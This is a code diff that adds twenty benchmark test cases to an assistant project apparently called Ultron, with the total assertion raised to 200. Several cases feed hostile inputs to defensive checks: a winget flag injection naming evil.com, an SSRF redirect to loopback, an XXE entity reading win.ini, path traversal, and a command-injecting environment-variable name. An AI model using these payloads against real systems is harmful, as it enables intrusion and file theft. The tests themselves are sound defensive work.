@@ -1593,6 +1593,203 @@ def _build_eval_cases() -> list[EvalCase]:
         EvalCase("RW-7", "real_world_task_execution", "val", "Validated file write + clean static AST verification pipeline", rw_write_audit_val),
     ])
 
+    # --- V9 MILESTONE SUITE (Iteration 87 Expansion: +20 Cases = 200 Total) ---
+    def ct_winget_inject_dev(b: UltronBrain, tp: Path) -> tuple[bool, str]:
+        from ultron.skills import system_updater
+
+        with patch("shutil.which", return_value="C:\\Windows\\System32\\winget.exe"), patch(
+            "ultron.skills.system_updater._run_cmd", return_value=(0, "ok", "")
+        ) as m_run:
+            r1 = system_updater.search_winget_package("")
+            r2 = system_updater.install_winget_package("--source http://evil.com foo")
+        ok = (not r1.get("ok")) and (not r2.get("ok")) and (m_run.call_count == 0)
+        return ok, f"{r1} | {r2}"
+
+    def er_mcp_null_val(b: UltronBrain, tp: Path) -> tuple[bool, str]:
+        from ultron.config import MCPConfig
+        from ultron.skills import mcp_client
+
+        cfg = MCPConfig(enabled=True, servers={"srv": {"command": "mock_mcp"}})
+        with patch("ultron.skills.mcp_client._dispatch_rpc", return_value={"jsonrpc": "2.0", "id": 2, "result": None}):
+            r_list = mcp_client.list_mcp_tools(cfg, "srv")
+            r_call = mcp_client.call_mcp_tool(cfg, "srv", "ping")
+        return bool(r_list.get("ok")) and bool(r_call.get("ok")), f"{r_list} | {r_call}"
+
+    def ed_tf_guards_dev(b: UltronBrain, tp: Path) -> tuple[bool, str]:
+        from ultron.config import AIConfig
+        from ultron.core.transformers_engine import TransformersEngine
+
+        eng = TransformersEngine(AIConfig())
+        with patch("ultron.core.transformers_engine.is_transformers_available", return_value=True):
+            vecs = eng.embed_texts([])
+            summ = eng.summarize("   ")
+            try:
+                eng.transcribe_wav(tp / "missing_audio.wav")
+                missed_err = False
+            except FileNotFoundError:
+                missed_err = True
+        return (vecs == []) and (summ == "") and missed_err, f"vecs={vecs}, summ={summ!r}, fnf={missed_err}"
+
+    def ct_ssrf_redir_dev(b: UltronBrain, tp: Path) -> tuple[bool, str]:
+        from ultron.config import WebConfig
+        from ultron.skills import web_agent
+
+        cfg = WebConfig(enabled=True, use_edge_profile=False)
+        redir = type(
+            "FakeRedir",
+            (),
+            {
+                "status_code": 302,
+                "ok": False,
+                "headers": {"Location": "http://127.0.0.1:8080/internal"},
+                "url": "https://public.example.org/start",
+                "close": staticmethod(lambda: None),
+            },
+        )()
+
+        def fake_get(u: str, **kw: Any) -> Any:
+            if "127.0.0.1" in u or kw.get("allow_redirects", True):
+                raise AssertionError(f"SSRF violation: connected to {u} with allow_redirects={kw.get('allow_redirects')}")
+            return redir
+
+        with patch("ultron.skills.web_agent.socket.getaddrinfo", return_value=[(2, 1, 6, "", ("93.184.216.34", 0))]), patch(
+            "ultron.skills.web_agent.requests.get", side_effect=fake_get
+        ):
+            r_fetch = web_agent.fetch_webpage("https://public.example.org/start", cfg)
+            r_dl = web_agent.download_file("https://public.example.org/start", tp, cfg)
+        ok = (not r_fetch.get("ok")) and (not r_dl.get("ok")) and ("blocked" in r_fetch.get("message", "").lower())
+        return ok, f"{r_fetch} | {r_dl}"
+
+    def pr_docx_xxe_val(b: UltronBrain, tp: Path) -> tuple[bool, str]:
+        import io
+        import zipfile
+        from ultron.core.rag import extract_document_text
+
+        buf = io.BytesIO()
+        with zipfile.ZipFile(buf, "w") as zf:
+            zf.writestr("word/document.xml", "<!DOCTYPE foo [<!ENTITY xxe SYSTEM 'file:///c:/windows/win.ini'>]><w><t>&xxe;</t></w>")
+        txt = extract_document_text(Path("evil.docx"), buf.getvalue())
+        deleted = b.butler.rag.delete_collection("nonexistent_c") if hasattr(b.butler.rag, "delete_collection") else -1
+        return (txt == "") and (deleted == 0), f"txt={txt!r}, del={deleted}"
+
+    def da_slope_lin_dev(b: UltronBrain, tp: Path) -> tuple[bool, str]:
+        with patch("ultron.skills.web_agent.answer_with_web_surf", side_effect=_mock_web):
+            r = b.process("slope between (1, 2) and (4, 11)")
+        ok = ("[WEB_SURF" not in r.reply) and ("3" in r.reply) and ("- 1" in r.reply or "-1" in r.reply)
+        return ok, r.reply
+
+    def mr_weighted_avg_val(b: UltronBrain, tp: Path) -> tuple[bool, str]:
+        with patch("ultron.skills.web_agent.answer_with_web_surf", side_effect=_mock_web):
+            r = b.process("weighted average values 80, 90 weights 1, 3")
+        return ("[WEB_SURF" not in r.reply) and ("87.5" in r.reply), r.reply
+
+    def ps_perm_dev(b: UltronBrain, tp: Path) -> tuple[bool, str]:
+        with patch("ultron.skills.web_agent.answer_with_web_surf", side_effect=_mock_web):
+            r = b.process("6 permute 2")
+        return ("[WEB_SURF" not in r.reply) and ("30" in r.reply), r.reply
+
+    def gk_date_days_val(b: UltronBrain, tp: Path) -> tuple[bool, str]:
+        with patch("ultron.skills.web_agent.answer_with_web_surf", side_effect=_mock_web):
+            r1 = b.process("what day of the week was 2024-07-04?")
+            r2 = b.process("days between 2024-01-01 and 2024-03-01")
+        ok = ("[WEB_SURF" not in r1.reply) and ("thursday" in r1.reply.lower()) and ("[WEB_SURF" not in r2.reply) and ("60" in r2.reply)
+        return ok, f"{r1.reply} | {r2.reply}"
+
+    def db_json_uni_dev(b: UltronBrain, tp: Path) -> tuple[bool, str]:
+        r1 = b.process("json.decoder.JSONDecodeError: Expecting value: line 1 column 1")
+        r2 = b.process("UnicodeDecodeError: 'charmap' codec can't decode byte 0x8d")
+        ok = ("json" in r1.reply.lower() and "decode" in r1.reply.lower()) and ("utf-8" in r2.reply.lower())
+        return ok, f"{r1.reply[:60]} | {r2.reply[:60]}"
+
+    def pr_mcp_cli_route_val(b: UltronBrain, tp: Path) -> tuple[bool, str]:
+        from ultron.skills import edge_browser
+
+        p_u, p_d = edge_browser.split_edge_profile(r'"C:\Users\Test\AppData\Local\Microsoft\Edge\User Data\Profile 3"')
+        return p_u.endswith("User Data") and p_d == "Profile 3", f"{p_u} | {p_d}"
+
+    def lr_syll_neg_val(b: UltronBrain, tp: Path) -> tuple[bool, str]:
+        r = b.process("evaluate logic: (not False) and (3 > 1)")
+        return "True" in r.reply, r.reply
+
+    def dm_path_trav_dev(b: UltronBrain, tp: Path) -> tuple[bool, str]:
+        from ultron.core.safety import is_within_dir
+
+        base = tp / "sandbox"
+        base.mkdir()
+        return (not is_within_dir(base / ".." / "escape.txt", base)) and is_within_dir(base / "ok.txt", base), "traversal check"
+
+    def cth_sys_info_dev(b: UltronBrain, tp: Path) -> tuple[bool, str]:
+        snap = b.process("system health")
+        return "cpu" in snap.reply.lower() and "ram" in snap.reply.lower(), snap.reply[:90]
+
+    def cr_sub_forget_val(b: UltronBrain, tp: Path) -> tuple[bool, str]:
+        b.butler.subconscious.learn_fact("prefers black coffee", kind="preference", topic="coffee")
+        before = b.butler.subconscious.recall_context("coffee", limit=4)
+        b.process("forget topic coffee")
+        after = b.butler.subconscious.recall_context("coffee", limit=4)
+        return ("coffee" in before.lower()) and ("coffee" not in after.lower()), f"before={bool(before)}, after={after!r}"
+
+    def ci_web_follow_val(b: UltronBrain, tp: Path) -> tuple[bool, str]:
+        from ultron.skills.web_agent import rewrite_followup_query
+
+        hist = [{"role": "user", "content": "tell me about Nikola Tesla"}]
+        rewritten = rewrite_followup_query("where was he born", hist)
+        return "tesla" in rewritten.lower(), rewritten
+
+    def nlu_polite_perm_dev(b: UltronBrain, tp: Path) -> tuple[bool, str]:
+        with patch("ultron.skills.web_agent.answer_with_web_surf", side_effect=_mock_web):
+            r = b.process("could you please calculate 5 choose 2")
+        return ("[WEB_SURF" not in r.reply) and ("10" in r.reply), r.reply
+
+    def wa_env_valid_dev(b: UltronBrain, tp: Path) -> tuple[bool, str]:
+        from ultron.skills import win11_settings
+
+        res = win11_settings.set_user_env_var("BAD=KEY;calc", "1")
+        return not res.get("ok"), str(res)
+
+    def rr_he_ast_val(b: UltronBrain, tp: Path) -> tuple[bool, str]:
+        # HumanEval-style clean function check via AST audit + syntax verification
+        from ultron.core.agent_builder import AgentBuilder
+
+        he_sol = (
+            "from typing import List\n"
+            "def has_close_elements(numbers: List[float], threshold: float) -> bool:\n"
+            "    for idx, elem in enumerate(numbers):\n"
+            "        for idx2, elem2 in enumerate(numbers):\n"
+            "            if idx != idx2 and abs(elem - elem2) < threshold:\n"
+            "                return True\n"
+            "    return False\n"
+        )
+        return AgentBuilder.audit_python_code(he_sol) == [], "HumanEval AST pass"
+
+    def rw_goal_chain_val(b: UltronBrain, tp: Path) -> tuple[bool, str]:
+        with patch("ultron.skills.win11_settings.get_clipboard", return_value={"ok": True, "text": "Build #200"}):
+            res = b.butler.task_runner._run_deterministic_plan("g200", "list tasks and read clipboard", on_progress=None)
+        return bool(res.get("ok")) and ("Build #200" in res.get("message", "")), res.get("message", "")[:90]
+
+    cases.extend([
+        EvalCase("CT-9", "critical_thinking", "dev", "Reject winget flag injection and blank package names", ct_winget_inject_dev),
+        EvalCase("ER-12", "error_recovery", "val", "MCP client handles null JSON-RPC result gracefully", er_mcp_null_val),
+        EvalCase("ED-10", "error_detection", "dev", "TransformersEngine guards empty embeddings, whitespace summary, and missing WAV", ed_tf_guards_dev),
+        EvalCase("CT-10", "critical_thinking", "dev", "Block SSRF via HTTP 302 redirects to loopback IP", ct_ssrf_redir_dev),
+        EvalCase("PR-14", "programming", "val", "DOCX extractor rejects XML DOCTYPE/ENTITY payloads and RAG deletes collections cleanly", pr_docx_xxe_val),
+        EvalCase("DA-10", "data_analysis", "dev", "Compute 2-point linear slope and y-intercept equation", da_slope_lin_dev),
+        EvalCase("MR-15", "mathematical_reasoning", "val", "Compute weighted arithmetic average", mr_weighted_avg_val),
+        EvalCase("PS-11", "problem_solving", "dev", "Compute nPr permutations cleanly", ps_perm_dev),
+        EvalCase("GK-8", "general_knowledge", "val", "Exact weekday lookup and Gregorian calendar day deltas", gk_date_days_val),
+        EvalCase("DB-12", "debugging", "dev", "Diagnose JSONDecodeError and UnicodeDecodeError offline", db_json_uni_dev),
+        EvalCase("PR-15", "programming", "val", "Split numbered Edge profile path safely with quotes", pr_mcp_cli_route_val),
+        EvalCase("LR-12", "logical_reasoning", "val", "Boolean AST logic evaluation with relational comparisons", lr_syll_neg_val),
+        EvalCase("DM-9", "decision_making", "dev", "Block directory traversal outside workspace sandbox", dm_path_trav_dev),
+        EvalCase("CTH-8", "creative_thinking", "dev", "System health telemetry report generation", cth_sys_info_dev),
+        EvalCase("CR-10", "context_retention", "val", "Topic-based forgetting removes targeted subconscious memories", cr_sub_forget_val),
+        EvalCase("CI-9", "conversational_intelligence", "val", "Coreference rewrite expands pronoun follow-ups accurately", ci_web_follow_val),
+        EvalCase("NLU-10", "natural_language_understanding", "dev", "Polite multi-word prefix before combinations math", nlu_polite_perm_dev),
+        EvalCase("WA-10", "windows_automation", "dev", "Reject invalid Windows environment variable name characters", wa_env_valid_dev),
+        EvalCase("RR-10", "research_retrieval", "val", "HumanEval-style Python solution passes zero-issue AST security audit", rr_he_ast_val),
+        EvalCase("RW-8", "real_world_task_execution", "val", "Deterministic planner chains tasks list and clipboard read", rw_goal_chain_val),
+    ])
+
     return cases
 
 
@@ -1650,7 +1847,8 @@ class TestIntelligenceBenchmark(unittest.TestCase):
 
     def test_benchmark_framework_runs(self) -> None:
         rep = run_benchmark()
-        self.assertGreaterEqual(rep["total_cases"], 180)
+        self.assertGreaterEqual(rep["total_cases"], 200)
+        self.assertEqual(rep["total_passed"], rep["total_cases"], [x for x in rep["results"] if not x["passed"]])
 
 
 if __name__ == "__main__":
